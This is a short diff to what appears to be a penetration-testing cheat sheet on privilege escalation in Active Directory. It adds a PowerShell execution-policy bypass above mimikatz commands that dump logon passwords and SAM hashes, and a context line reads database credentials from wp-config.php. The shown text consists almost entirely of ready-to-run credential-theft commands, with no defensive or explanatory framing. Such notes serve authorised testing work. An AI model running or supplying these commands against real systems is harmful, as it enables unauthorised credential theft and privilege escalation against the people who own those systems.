@@ -244,6 +244,7 @@ e.g. `cat wp-config.php | grep DB`
 ## PE for Active Directory
 mimikatz tool
 ```
+powershell -ep bypass
 .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
 .\mimikatz.exe "token::elevate" "lsadump::sam" "exit"
 
